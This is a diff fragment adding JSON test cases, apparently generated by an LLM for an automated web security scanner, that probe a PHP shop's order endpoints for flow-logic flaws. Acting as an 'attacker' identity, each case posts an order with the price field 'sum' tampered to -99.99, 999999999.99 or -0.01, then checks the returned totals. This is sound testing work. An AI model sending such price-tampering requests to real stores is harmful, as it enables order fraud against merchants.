+    "description": "Drive the order flow with 'sum'=-99.99; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "sum",
+        "value": -99.99
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "flow-6",
+    "vuln_class": "flow_logic",
+    "description": "Drive the order flow with 'sum'=999999999.99; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "sum",
+        "value": 999999999.99
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  },
+  {
+    "id": "flow-7",
+    "vuln_class": "flow_logic",
+    "description": "Drive the order flow with 'sum'=-0.01; if the server accepts it, check the computed total stays arithmetically consistent (total == subtotal + tax).",
+    "steps": [],
+    "mutation": {
+      "type": "stateful_flow",
+      "plan": [
+        {
+          "name": "add",
+          "method": "POST",
+          "path": "/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "mutable_field": "sum",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1
+          }
+        },
+        {
+          "name": "view_orders",
+          "method": "GET",
+          "path": "/index.php/Home/Index/getAllOrderData?uid=38",
+          "identity": "attacker",
+          "observe": true,
+          "totals": true
+        }
+      ],
+      "mutate": {
+        "step": "add",
+        "field": "sum",
+        "value": -0.01
+      }
+    },
+    "identity": "attacker",
+    "source": "llm"
+  }
+]
